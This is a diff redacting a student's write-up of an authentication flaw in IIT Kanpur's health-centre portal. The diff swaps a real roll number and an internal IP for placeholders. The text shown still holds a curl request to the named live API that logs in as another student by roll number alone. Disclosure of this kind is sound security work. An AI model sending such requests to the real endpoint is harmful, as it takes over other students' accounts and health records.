@@ -23,8 +23,8 @@ Now the OA and HCPS are running on different servers, so how do they communicate
 ```html
 <form id='hiddenForm' action='https://hcpsapi.iitk.ac.in:8180/hcapi/redirect' method='post'>
   <input type='hidden' name='x_key' value='<64-hex-static-secret>'>
-  <input type='hidden' name='master_key' value='250630'>
-  <input type='hidden' name='ip_key' value='172.31.1.20'>
+  <input type='hidden' name='master_key' value='<ROLL_NO>'>
+  <input type='hidden' name='ip_key' value='<INTERNAL_IP>'>
 </form>
 ```
 The HCPS server takes those three fields and hands back a one-time `auth_token`, which it immediately exchanges for a full login session.
@@ -39,7 +39,7 @@ Anyway so key takeaway is that **only the roll number as the master key identifi
 There's a command line utility called `cURL` which lets you send raw HTTP requests without a browser, it's every developer's and hacker's favourite tool.
 With my roommate's explicit consent, I entered his roll number and sent the request:
 ```bash
-curl -I 'https://hcpsapi.iitk.ac.in:8180/api/hcapi/redirect?x_key=<STATIC_X_KEY>&master_key=250633&ip_key='
+curl -I 'https://hcpsapi.iitk.ac.in:8180/api/hcapi/redirect?x_key=<STATIC_X_KEY>&master_key=<ROLL_NO>&ip_key='
 ```
 Due to the form's design, as mentioned above, the HCPS server had no way to distinguish my raw `cURL` request apart from a legitimate browser redirect coming from OA.
 
